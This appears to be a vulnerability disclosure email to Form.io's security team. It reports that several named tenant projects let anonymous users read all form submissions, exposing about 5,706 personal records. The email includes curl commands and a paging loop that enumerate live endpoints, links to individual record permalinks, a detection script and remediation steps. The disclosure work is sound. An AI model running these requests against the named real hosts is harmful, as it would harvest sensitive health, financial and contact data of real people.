@@ -1,0 +1,205 @@
+Subject: Technical Analysis — Anonymous Submission Access in *.form.io Tenant Projects (5,706 records)
+
+To: security@form.io
+
+Hello Form.io Security Team,
+
+This is the technical follow-up to the PII exposure report sent on 2026-12-13.
+It explains what the issue is, what happened, and how to verify and fix it.
+
+Researchers: Pallavii5, Palalvi
+Severity: High — CVSS 3.1 AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N = 7.5
+Class: Broken access control -> sensitive data exposure (CWE-200, CWE-359)
+
+------------------------------------------------------------------
+1. WHAT THE ISSUE IS
+------------------------------------------------------------------
+
+Form.io lets a project owner configure Submission Access per form. On several
+tenant projects the "Read All" entry includes the project's Anonymous role:
+
+   {"type":"read_all","roles":["<anonymous-role-id>"]}
+
+Any request without a JWT is assigned that anonymous role, so
+GET /{form}/submission returns every submission with every field. No account,
+cookie or token is needed.
+
+------------------------------------------------------------------
+2. WHAT HAPPENED
+------------------------------------------------------------------
+
+1. Tenant forms were configured with read_all -> Anonymous (likely for a
+   public lookup or registration flow).
+2. Real records accumulated over time (5,601 health-screening records on the
+   San Francisco tenant alone).
+3. The API correctly applied the rule: unauthenticated request -> anonymous
+   role -> read_all passes -> all submissions returned.
+4. GET /access is public and publishes the rule and form paths, so the forms
+   are discoverable without guessing.
+5. ?limit/?skip pages the whole collection; /{form}/submission/{id} returns
+   single records.
+
+------------------------------------------------------------------
+3. FORM.IO ACCESS MODEL
+------------------------------------------------------------------
+
+- A project owns roles: administrator, authenticated, anonymous (default).
+- A form has submissionAccess entries: {type, roles:[role-ids]}.
+- The server resolves caller roles from x-jwt-token, or anonymous if absent.
+- Permission check (simplified, from the formio server):
+
+  typedAccess(type) =
+    access[entity.type][type] &&
+    (access[entity.type][type] === true ||
+     (access[entity.type][type].length &&
+      _.intersection(access[entity.type][type], access.roles).length));
+
+  hasAllAccess = typedAccess('read_all');
+
+If read_all.roles contains the anonymous role ID, the request passes.
+
+Request flow:
+
+  Anonymous client
+    -> GET /checkyourhealthforcitystaffv2/submission?limit=3
+       (no cookie, no x-jwt-token, no Authorization)
+    -> resolve roles -> ["<anonymous role id>"]
+    -> typedAccess("read_all") = intersection(read_all.roles, roles) != empty
+    -> find({form: <form id>}) with access filter
+    -> 200 OK [ {data:{...}}, {data:{...}}, ... ]
+
+------------------------------------------------------------------
+4. AFFECTED PROJECTS AND ROLE IDS
+------------------------------------------------------------------
+
+sfds.form.io        anonymous 5e6febe6392a754cb3cf954d
+  /checkyourhealthforcitystaffv2  5,601 records
+  /cannabisgrantapplication          91 records
+  /vaccine-signups                    2 records
+
+s9.form.io          anonymous 5a24458eb2958800016271d1
+  /s9demouserform                     1 record
+  /cpuserform                         1 record
+  /hoereports                         1 record
+  /hoe/order                          2 records
+
+nufsmbsa.form.io    anonymous 6070af9e8b7b915ae22012e1
+  /bsalabdatabase                     4 records
+
+carelogic.form.io   anonymous 5cf7c4c6836bafb8d6b3717b
+  /user                               3 records
+
+Total: 5,706 records.
+
+Data classes:
+- sfds health: name, employee number, department, division, work location,
+  cleartowork health status.
+- sfds cannabis: applicant name, email, phone, business name/address, tax
+  number, ownership %, licence types, rent/financial plans.
+- sfds vaccine: name, email, phone, job, ZIP, age, health-risk answers,
+  insurance carrier.
+- s9: user names/emails, customer order name/address/phone, Drive/Airtable IDs.
+- nufsmbsa: PI name/email, department, room, research admins, chart strings.
+- carelogic: user emails.
+
+------------------------------------------------------------------
+5. REPRODUCTION (NO AUTH)
+------------------------------------------------------------------
+
+# anonymous role
+curl -s https://sfds.form.io/access | jq '.roles.anonymous._id'
+# "5e6febe6392a754cb3cf954d"
+
+# the rule
+curl -s https://sfds.form.io/access \
+  | jq '.forms["checkyourhealthforcitystaffv2"].submissionAccess[]
+        | select(.type=="read_all")'
+
+# records (HTTP 200)
+curl -s 'https://sfds.form.io/checkyourhealthforcitystaffv2/submission?limit=3' | jq .
+
+# count (limit caps at 1000)
+for s in 0 1000 2000 3000 4000 5000; do
+  curl -s "https://sfds.form.io/checkyourhealthforcitystaffv2/submission?limit=1000&skip=$s" | jq 'length'
+done
+# 1000 1000 1000 1000 1000 601 -> 5,601
+
+# single record
+curl -s 'https://sfds.form.io/checkyourhealthforcitystaffv2/submission/608326073aaba79d425bebfe' | jq .
+
+------------------------------------------------------------------
+6. IMPACT
+------------------------------------------------------------------
+
+- Unauthenticated, uncached enumeration of the full collection.
+- 5,601 employees: identifiers, departments, work locations, health clearance.
+- 91 applicants: contact + tax/financial detail.
+- Vaccine signups: health-risk answers and insurance carriers.
+- Lab data: PI emails, rooms, chart strings.
+- The same pattern exists on multiple tenants; /access makes them all
+  discoverable from one entry point.
+- Employee health data is sensitive under CCPA/CPRA (and GDPR where applicable).
+
+------------------------------------------------------------------
+7. DETECTION SCRIPT
+------------------------------------------------------------------
+
+for h in sfds s9 nufsmbsa carelogic; do
+  echo "== $h"
+  anon=$(curl -s "https://$h.form.io/access" | jq -r '.roles.anonymous._id')
+  curl -s "https://$h.form.io/access" \
+    | jq -r --arg a "$anon" '.forms | to_entries[]
+        | select(.value.submissionAccess[]? | select(.type=="read_all" and (.roles|index($a))))
+        | .value.path'
+done
+
+------------------------------------------------------------------
+8. REMEDIATION
+------------------------------------------------------------------
+
+1. Per form: Form.io builder -> Form -> Access -> Submissions -> Read All ->
+   replace Anonymous with Authenticated (or a specific role). Keep Read Own if
+   users should see their own submissions.
+2. API:
+   GET  https://sfds.form.io/form/<FORM_ID>          (as project admin)
+   PUT  https://sfds.form.io/form/<FORM_ID>
+        set submissionAccess read_all roles to [<AUTHENTICATED_ROLE_ID>]
+3. Verify: the same anonymous URL must return 401 and /access must no longer
+   list the anonymous role under read_all.
+4. Interim: minimise fields on public forms, or split public lookup data from
+   private records.
+
+------------------------------------------------------------------
+9. EVIDENCE
+------------------------------------------------------------------
+
+Repo: https://github.com/Pallavii5/formio-pii-bug-bounty
+Technical report: https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/TECHNICAL-REPORT.md
+Illustrated draft: https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/DRAFT-REPORT.md
+Submission report: https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/HACKERONE-REPORT.md
+PoC: https://github.com/Pallavii5/formio-pii-bug-bounty/blob/main/poc.sh
+Screenshots: https://github.com/Pallavii5/formio-pii-bug-bounty/tree/main/screenshots
+Raw evidence: https://github.com/Pallavii5/formio-pii-bug-bounty/tree/main/evidence
+
+Sample record permalinks (HTTP 200, no auth):
+https://sfds.form.io/checkyourhealthforcitystaffv2/submission/608326073aaba79d425bebfe
+https://sfds.form.io/cannabisgrantapplication/submission/5f88b277658daf0eeab36c0f
+https://sfds.form.io/vaccine-signups/submission/600b1169dc7abd2f078518bc
+https://s9.form.io/s9demouserform/submission/5dfd35bc6c404f2596e2ac9e
+https://nufsmbsa.form.io/bsalabdatabase/submission/61927913dce533363a5ca363
+https://carelogic.form.io/user/submission/5d08dd020952e421e0f41240
+
+------------------------------------------------------------------
+10. TIMELINE
+------------------------------------------------------------------
+
+2026-12-12  Issue discovered during wildcard recon (*.form.io)
+2026-12-13  Counts and evidence confirmed; screenshots captured
+2026-12-13  Initial report emailed to security@form.io (ack received)
+2026-12-13  Technical analysis prepared
+
+Happy to provide additional evidence or coordinate on disclosure.
+
+Best regards,
+Pallavii5 and Palalvi
+contact@hexasentra.com
